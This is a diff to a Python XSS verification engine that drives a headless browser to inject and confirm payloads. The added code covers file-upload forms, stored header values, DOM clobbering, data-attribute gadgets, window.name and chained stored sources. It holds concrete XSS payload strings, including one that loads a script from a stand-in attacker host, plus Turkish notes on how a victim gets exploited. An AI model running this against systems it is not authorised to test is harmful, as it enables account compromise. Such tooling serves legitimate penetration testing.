@@ -1,5 +1,6 @@
 from __future__ import annotations
 
+import html as html_mod
 import json
 import os
 import re
@@ -8,7 +9,7 @@ import subprocess
 import threading
 import time
 import weakref
-from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
+from urllib.parse import parse_qsl, quote, urlencode, urljoin, urlsplit, urlunsplit
 
 from . import adapt, domtaint, memguard, params, rcache, runlog, transport
 
@@ -493,6 +494,15 @@ _FORM_POST_MULTI_JS = (
     "i.name=n;i.value=v;f.appendChild(i);}"
     "document.body.appendChild(f);f.submit();}")
 
+_FORM_FILE_JS = (
+    "([a,pairs,fn,name])=>{const f=document.createElement('form');f.method='POST';"
+    "f.action=a;f.enctype='multipart/form-data';"
+    "for(const [n,v] of pairs){const i=document.createElement('input');"
+    "i.name=n;i.value=v;f.appendChild(i);}"
+    "const fi=document.createElement('input');fi.type='file';fi.name=fn;"
+    "const dt=new DataTransfer();dt.items.add(new File(['xpars'],name,{type:'text/plain'}));"
+    "fi.files=dt.files;f.appendChild(fi);document.body.appendChild(f);f.submit();}")
+
 _FETCH_WRITE_JS = (
     "async ([u,b,ct])=>{try{const r=await fetch(u,{method:'POST',"
     "headers:{'Content-Type':ct},body:b});const rct=(r.headers.get('content-type')||'')"
@@ -544,6 +554,8 @@ class Engine:
         self._read_only = False
         self._fr_ok = weakref.WeakKeyDictionary()
         self._pp_seen = {}
+        self._gadget_cache = {}
+        self._hdr_second = 0
         self._csp_seen = []
         self._struct = {}
         self.n_dead_frames = 0
@@ -948,17 +960,38 @@ class Engine:
             return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"))
 
         if method == "HEADER":
+            f["stored_after"] = False
+            hval = transport.header_value(name, payload, f.get("header_wrap")) \
+                if f.get("header_wrap") else payload
             try:
-                self.ctx.set_extra_http_headers({**self.auth_headers, name: payload})
+                self.ctx.set_extra_http_headers({**self.auth_headers, name: hval})
             except Exception:
                 return []
             try:
-                return self._run(lambda p: p.goto(url, wait_until="domcontentloaded"))
+                first = self._run(lambda p: p.goto(url, wait_until="domcontentloaded"))
             finally:
                 try:
                     self.ctx.set_extra_http_headers(dict(self.auth_headers))
                 except Exception:
                     pass
+            gm = self._gmark
+            if gm and self._fired(first, gm):
+                return first
+            if not gm and first:
+                return first
+            if self._hdr_second >= HEADER_SECOND_MAX:
+                return first
+            self._hdr_second += 1
+            try:
+                self.ctx.request.get(url, headers={**self.auth_headers, name: hval},
+                                     timeout=int(self.timeout * 1000), fail_on_status_code=False)
+            except Exception:
+                pass
+            second = self._run(lambda p: p.goto(url, wait_until="domcontentloaded"))
+            if gm and self._fired(second, gm):
+                f["stored_after"] = True
+                return second
+            return first or second
 
         if method == "COOKIE":
             cname = name.split(":", 1)[1] if ":" in name else "xpars"
@@ -980,23 +1013,35 @@ class Engine:
                 except Exception:
                     pass
 
+        if method == "POST" and f.get("file_field"):
+            fvals = f.get("form_values") or {}
+            pairs = [[n, fvals.get(n, "1")] for n in (f.get("form_fields") or [])]
+
+            def nav(p):
+                p.goto("about:blank")
+                p.evaluate(_FORM_FILE_JS, [url, pairs, name, payload])
+            return self._run(nav)
+
         if method == "POST":
             fields = f.get("form_fields")
             if fields:
                 fvals = f.get("form_values") or {}
-                pairs = [[n, (payload if n == name else fvals.get(n, "1"))]
+                sent = transport.field(f.get("transport"), payload)
+                pairs = [[n, (sent if n == name else fvals.get(n, "1"))]
                          for n in fields]
                 if name not in fields:
-                    pairs.append([name, payload])
+                    pairs.append([name, sent])
 
                 def nav(p):
                     p.goto("about:blank")
                     p.evaluate(_FORM_POST_MULTI_JS, [url, pairs])
                 return self._run(nav)
 
+            sent = transport.field(f.get("transport"), payload)
+
             def nav(p):
                 p.goto("about:blank")
-                p.evaluate(_FORM_POST_JS, [url, name, payload])
+                p.evaluate(_FORM_POST_JS, [url, name, sent])
             return self._run(nav)
 
         if method in ("POST-JSON", "GRAPHQL"):
@@ -1063,6 +1108,12 @@ class Engine:
 
     def _confirm_with(self, f, m, method) -> bool:
         self._csp_seen = []
+        self._hdr_second = 0
+        if f.get("probe") == "clobber":
+            if self._dom_gadgets(f, m, method):
+                return True
+            f["verified"] = False
+            return False
         contexts = f.get("contexts") or ([f.get("context")] if f.get("context") else [])
         cands = _marker_variants(f.get("working_payloads"), m)
         seen = set(cands)
@@ -1133,6 +1184,9 @@ class Engine:
                     "CSP atlatildi: " + why
                 f["csp_bypass"] = why
                 return True
+        if fallback is None and "html" in (f.get("contexts") or [f.get("context")]) \
+                and self._dom_gadgets(f, m, method):
+            return True
         if fallback is not None:
             self._mark_verified(f, fallback[0], m, fallback[1], "interaction", method)
             self._poc_form(f, fallback[0], m)
@@ -1140,6 +1194,71 @@ class Engine:
         if self._csp_seen:
             f["csp"] = self._csp_seen[-1][:300]
         f["verified"] = False
+        return False
+
+    def _attr_gadgets(self, url):
+        return domtaint.attr_gadget_names(self._page_scripts(url))
+
+    def _page_scripts(self, url):
+        cache = self._gadget_cache
+        key = url.split("#")[0]
+        if key in cache:
+            return cache[key]
+        texts = []
+        try:
+            r = self.ctx.request.get(key, headers=dict(self.auth_headers),
+                                     timeout=int(self.timeout * 1000),
+                                     fail_on_status_code=False)
+            texts.append(r.text())
+        except Exception:
+            pass
+        host = urlsplit(key).netloc
+        for src in _SCRIPT_SRC_RE.findall(texts[0] if texts else "")[:GADGET_SCRIPTS]:
+            full = urljoin(key, html_mod.unescape(src))
+            if urlsplit(full).netloc != host:
+                continue
+            try:
+                r = self.ctx.request.get(full, timeout=int(self.timeout * 1000),
+                                         fail_on_status_code=False)
+                texts.append(r.text()[:400000])
+            except Exception:
+                continue
+        text = "\n".join(texts)
+        if len(cache) > 60:
+            cache.clear()
+        cache[key] = text
+        return text
+
+    def _dom_gadgets(self, f, m, method):
+        url = f.get("url") or ""
+        names = self._attr_gadgets(url)
+        for payload in _attr_gadget_payloads(names, m):
+            if not self._fired(self._inject(f, payload), m):
+                continue
+            self._mark_verified(f, payload, m, self._shot, self._phase_of(m), method)
+            why = ("sayfanin kendi betigi %s ozniteligini okuyup calistiriyor (betik "
+                   "araci); yuk betik etiketi tasimadan calisir"
+                   % ", ".join("data-" + n for n in names[:4]))
+            f["note"] = ((f.get("note") + "; ") if f.get("note") else "") + why
+            if self._csp_seen:
+                f["csp_bypass"] = why
+            return True
+        targets = domtaint.clobber_targets(self._page_scripts(url))
+        for body in domtaint.clobber_payloads(targets, m):
+            for payload in (body, '">' + body):
+                if not self._fired(self._inject(f, payload), m):
+                    continue
+                self._mark_verified(f, payload, m, self._shot, self._phase_of(m), method)
+                why = ("DOM ezme: id ve name oznitelikli zararsiz etiketler sayfanin "
+                       "okudugu genel degiskeni (%s) eziyor; betik adresi saldirgana "
+                       "donuyor" % ", ".join(["document.currentScript"]
+                                             + [g for g, _ in targets][:4]))
+                f["how"] = "dom-clobbering"
+                f["severity"] = "high"
+                f["note"] = why
+                if self._csp_seen:
+                    f["csp_bypass"] = why
+                return True
         return False
 
     def _poc_form(self, f, payload, m):
@@ -1171,7 +1290,17 @@ class Engine:
             f["how"] = "browser-execution-interaction"
             f["severity"] = "high"
             f["note"] = "kullanici etkilesimi gerekir (gorunur elemanda hover/click/focus)"
-        if method in ("HEADER", "COOKIE"):
+        if method == "HEADER" and f.get("stored_after"):
+            f["severity"] = "high"
+            f["how"] = "stored-header-execution"
+            f["note"] = ("saklanan: %s basligiyla gonderilen deger kaydediliyor ve basligi "
+                         "gondermeyen sonraki ziyaretcinin sayfasinda calisiyor" % f.get("param"))
+        elif method == "HEADER" and f.get("header_wrap") == "refq":
+            f["severity"] = "high"
+            f["note"] = ("Referer adresindeki sorgu parametresi cozulup yaziliyor; saldirgan "
+                         "sayfasi <meta name=referrer content=unsafe-url> ile kendi "
+                         "adresine yuku koyup kurbani hedefe yonlendirir")
+        elif method in ("HEADER", "COOKIE"):
             f["severity"] = "medium"
             f["note"] = ("kurbanin tarayicisi bu %s degerini gondermez; zincir (CRLF, "
                          "cookie enjeksiyonu, onbellek zehirleme) olmadan cogu programda "
@@ -1305,7 +1434,7 @@ class Engine:
         shapes = domtaint.mine_msg_shapes(srcs)
         self._shapes = shapes
         raw = []
-        for og in (list(origins[:1]) + more)[:2]:
+        for og in (list(origins[:1]) + more)[:3]:
             for i, sh in enumerate(shapes):
                 c = plan.canary("m", "sekil%d|%s" % (i, og)) + suffix
                 c2 = plan.canary("m", "sekilj%d|%s" % (i, og)) + suffix
@@ -1423,6 +1552,11 @@ class Engine:
                     self._store_info = page.evaluate(domtaint.STORE_INFO_JS)
                 except Exception:
                     self._store_info = None
+                try:
+                    for r in page.evaluate(domtaint.STORE_SNAP_JS, plan.prefix) or []:
+                        cons.append("__xtw:" + json.dumps(r))
+                except Exception:
+                    pass
             try:
                 refflag = bool(page.evaluate("() => !!window.__xtref"))
             except Exception:
@@ -1447,6 +1581,12 @@ class Engine:
         self._new_names = new_names
         self._obs_status = status
         self._obs_ref = refflag
+        if not suffix:
+            host = urlsplit(url).netloc
+            for wr in domtaint.writes_from(plan, cons):
+                _WRITERS.setdefault((host, wr["kind"], wr["key"]),
+                                    {"url": url.split("#")[0] if wr["source"][0] != "f"
+                                     else url, "source": list(wr["source"])})
         return plan, target, domtaint.hits_from(plan, recs, navs, errs, target), framework
 
     def _observe_secondary(self, url, do_path, do_ref):
@@ -1563,11 +1703,13 @@ class Engine:
         recs = domtaint.records(vals, cons)
         return domtaint.hits_from(plan, recs, [], errs, target)
 
-    def _load_plan(self, plan, target):
+    def _load_plan(self, plan, target, init=None):
         cons, errs, vals, names = [], [], [], []
         page = self._new_page()
         try:
             page.add_init_script(domtaint.hook_script(plan.prefix))
+            if init:
+                page.add_init_script(init)
             page.on("console", lambda m: cons.append(m.text) if "__xt" in (m.text or "") else None)
             page.on("pageerror", lambda e: errs.append(str(e)))
             page.on("dialog", lambda d: _safe_dismiss(d))
@@ -1611,6 +1753,79 @@ class Engine:
                 hits.extend(self._load_plan(plan, domtaint.struct_url(url, param, enc, obj, one)))
         return hits
 
+    def chain_stored(self, d):
+        key = d.get("store_key") or []
+        if len(key) != 2 or not d.get("verified") or not d.get("precondition"):
+            return False
+        reader = d.get("url") or ""
+        w = _WRITERS.get((urlsplit(reader).netloc, key[0], key[1]))
+        old = d.get("confirm_marker")
+        if not w or not old or not d.get("verified_payload"):
+            return False
+        m = new_marker()
+        payload = d["verified_payload"].replace(old, m)
+        try:
+            target = domtaint.inject_url(w["url"], tuple(w["source"]), payload)
+        except Exception:
+            return False
+
+        def nav(p):
+            p.goto(target, wait_until="domcontentloaded")
+            p.wait_for_timeout(400)
+            p.goto(reader, wait_until="domcontentloaded")
+        self._gmark = m
+        try:
+            fired = self._fired(self._run(nav, wait=self.dom_wait), m)
+        finally:
+            self._gmark = None
+        if not fired:
+            d["note"] = ((d.get("note") + "; ") if d.get("note") else "") + \
+                ("%s adresi bu degeri adresten yaziyor ama yuk o yoldan calismadi"
+                 % w["url"])
+            return False
+        d.pop("precondition", None)
+        d.pop("conditional", None)
+        d["severity"] = "high"
+        d["how"] = "dom-execution-chain"
+        d["chain"] = [target, reader]
+        d["poc"] = target
+        d["payload"] = payload
+        d["verified_payload"] = payload
+        d["confirm_marker"] = m
+        d["note"] = ("zincir: %s adresi parametre degerini %s icine yaziyor; kurban bu "
+                     "adresi actiktan sonra %s sayfasina gelince yuk calisir"
+                     % (w["url"], (d.get("sources") or ["depo"])[0], reader))
+        return True
+
+    def _observe_name(self, url):
+        text = "\n".join(str(v) for v in (getattr(self, "_obs_scripts", None) or {}).values())
+        shapes = domtaint.name_shapes(text)
+        self._name_shapes = shapes
+        hits = []
+        for i, sh in enumerate(shapes):
+            plan = domtaint.Plan(url, [], common=False)
+            c = plan.canary("w", "sekil%d" % i)
+            val = json.dumps(domtaint.fill_shape(sh, c))
+            hits.extend(self._load_plan(plan, url.split("#")[0],
+                                        init="window.name=%s;" % json.dumps(val)))
+            if hits:
+                break
+        return hits
+
+    def _observe_keep(self, url):
+        text = "\n".join(str(v) for v in (getattr(self, "_obs_scripts", None) or {}).values())
+        if not domtaint.KEEP_HINT_RE.search(text):
+            return []
+        host = urlsplit(url).netloc
+        if not host or not urlsplit(url).query:
+            return []
+        tail = "//" + host
+        hits = self._observe(url, [], common=False, suffix=tail)[2]
+        for h in hits:
+            if h["source"][0] == "q":
+                h["keep"] = tail
+        return [h for h in hits if h.get("keep")]
+
     def _observe_pp(self, url):
         info = getattr(self, "_store_info", None) or {}
         text = "\n".join([info.get("text") or ""]
@@ -1648,6 +1863,10 @@ class Engine:
             return self._run(lambda p: p.goto(target, wait_until="domcontentloaded"),
                              hashnav=(kind in ("h", "k")), wait=w)
         if kind == "w":
+            sm = re.match(r"sekil(\d+)$", str(name))
+            shapes = getattr(self, "_name_shapes", None) or []
+            if sm and int(sm.group(1)) < len(shapes):
+                payload = json.dumps(domtaint.fill_shape(shapes[int(sm.group(1))], payload))
             return self._dom_inject(url, "name", payload)
         if kind in ("l", "e", "c"):
             tpl = (getattr(self, "_store_shapes", None) or {}).get((kind, name))
@@ -1748,7 +1967,8 @@ class Engine:
         if st_hits:
             seen_k = {(h["sink"], h["source"]) for h in hits}
             hits = hits + [h for h in st_hits if (h["sink"], h["source"]) not in seen_k]
-        for extra_fn in (self._observe_struct, self._observe_pp):
+        for extra_fn in (self._observe_struct, self._observe_pp, self._observe_keep,
+                         self._observe_name):
             try:
                 more_hits = extra_fn(page_url)
             except Exception as e:
@@ -1828,6 +2048,12 @@ class Engine:
                                             h.get("canary", ""), m)
             if src[0] == "p":
                 pls = [x.replace("alert(/%s/.source)" % m, "alert('%s')" % m) for x in pls]
+            if h.get("keep"):
+                pls = [x + h["keep"] for x in pls]
+                lead["note"] = ("sayfa degerde kendi konak adini ariyor; yukun sonuna %s "
+                                "eklenince denetim geciliyor" % h["keep"])
+            elif src[0] in ("q", "f", "h", "k"):
+                pls = pls + [quote(x, safe="") for x in pls[:3]]
             for payload in pls:
                 if self._fired(self._exploit_nav(page_url, src, payload), m):
                     phase = self._phase_of(m)
@@ -1870,11 +2096,19 @@ class Engine:
                                      "cerceveleyebilmesi ya da window.open ile acabilmesi "
                                      "gerekir; kabul edilen origin: %s" % og)
                     elif src[0] == "w":
+                        sm = re.match(r"sekil(\d+)$", str(src[1]))
+                        shp = getattr(self, "_name_shapes", None) or []
+                        if sm and int(sm.group(1)) < len(shp):
+                            notes.append("window.name JSON olarak cozuluyor; bicim: %s" % (
+                                json.dumps(domtaint.fill_shape(shp[int(sm.group(1))],
+                                                               "PAYLOAD"))[:400]))
                         notes.append("window.name kaynakli: saldirgan sayfa hedefi isimli "
                                      "pencerede acar")
                     elif src[0] in ("l", "e", "c"):
                         lead["severity"] = "medium"
                         lead["precondition"] = "stored-source"
+                        lead["conditional"] = True
+                        lead["store_key"] = [src[0], str(src[1])]
                         notes.append("%s kaynakli: tek basina URL ile tetiklenmez; saldirganin "
                                      "bu degeri yazabilmesi gerekir (ayni origin'de baska bir "
                                      "enjeksiyon, alt alan adindan cerez yazma ya da degeri "
@@ -1897,10 +2131,9 @@ class Engine:
         trace["atlanan"] = skipped
         scripts = getattr(self, "_obs_scripts", None) or {}
         doc_text = scripts.get("\x00belge") or ""
-        blob = doc_text + "\n" + "\n".join(str(v)[:200000] for k, v in scripts.items()
-                                           if k != "\x00belge")
-        wraps = [w for w in CSTI_WRAPS
-                 if w[0] in blob or "".join("\\" + ch for ch in w[0]) in blob]
+        wraps = domtaint.template_wraps(
+            doc_text, "\n".join(str(v)[:200000] for k, v in scripts.items()
+                                if k != "\x00belge"))
         if framework or wraps:
             c = self.csti_page(page_url, names, wraps)
             if c is not None:
@@ -2082,6 +2315,30 @@ def note_gadgets(findings):
             lst.append(item)
 
 
+_WRITERS = {}
+HEADER_SECOND_MAX = 3
+GADGET_SCRIPTS = 6
+_SCRIPT_SRC_RE = re.compile(r"<script\b[^>]*?\bsrc\s*=\s*[\"']?([^\"'\s>]+)", re.IGNORECASE)
+
+
+def _attr_gadget_payloads(names, m):
+    if not names:
+        return []
+    call = "alert(/%s/.source)" % m
+    values = ("data:text/javascript,%s" % call,
+              "https://%s/%s.js" % (domtaint.ATTACKER_HOST, m),
+              call,
+              "<img src=x onerror=%s>" % call,
+              "javascript:%s" % call)
+    out = []
+    for v in values:
+        attrs = " ".join('data-%s="%s"' % (n, v) for n in names)
+        body = "<div %s>x</div>" % attrs
+        out.append(body)
+        out.append('">' + body)
+    return out
+
+
 def _csp_candidates(seen, f, m):
     d = _csp_directives(seen[-1])
     src = d.get("script-src-elem") or d.get("script-src") or d.get("default-src")
@@ -2143,8 +2400,6 @@ def _src_label(src):
             "m": "postMessage:" + str(name).split("|")[0]}.get(kind, str(src))
 
 
-CSTI_WRAPS = (("{{", "}}"), ("[[", "]]"), ("${", "}"), ("#{", "}"), ("<%=", "%>"),
-              ("{%", "%}"), ("[%", "%]"), ("{", "}"))
 BROWSER_LOCALE = "en-US"
 VERIFY_METHODS = ("GET", "CSTI-GET", "PATH", "POST", "POST-JSON", "GRAPHQL",
                   "HEADER", "COOKIE", "STORED")
@@ -2638,6 +2893,7 @@ def run(findings, dom=None, timeout=8.0, headless=True, capture=False,
         return summary
     static_new = list(dom)
     note_gadgets(findings)
+    _WRITERS.clear()
     box = _EngineBox(dict(timeout=timeout, headless=headless, capture=capture,
                           storage_state=storage_state, auth_headers=auth_headers,
                           dom_wait=dom_wait, user_agent=user_agent,
@@ -2851,6 +3107,20 @@ def run(findings, dom=None, timeout=8.0, headless=True, capture=False,
             if static_one(d, k, on_confirm_start):
                 hung.add(u)
                 again.append(("s", d, k))
+        for d in dom:
+            if d.get("store_key") and d.get("verified") and d.get("precondition") \
+                    and _WRITERS:
+                eng = box.get()
+                eng.begin(d.get("url"))
+                try:
+                    eng.chain_stored(d)
+                except KeyboardInterrupt:
+                    raise
+                except Exception as exc:
+                    if _lost_error(exc):
+                        raise
+                finally:
+                    eng.end()
         for kind, obj, k in again:
             u = _key_url(k)
             if u in dead:
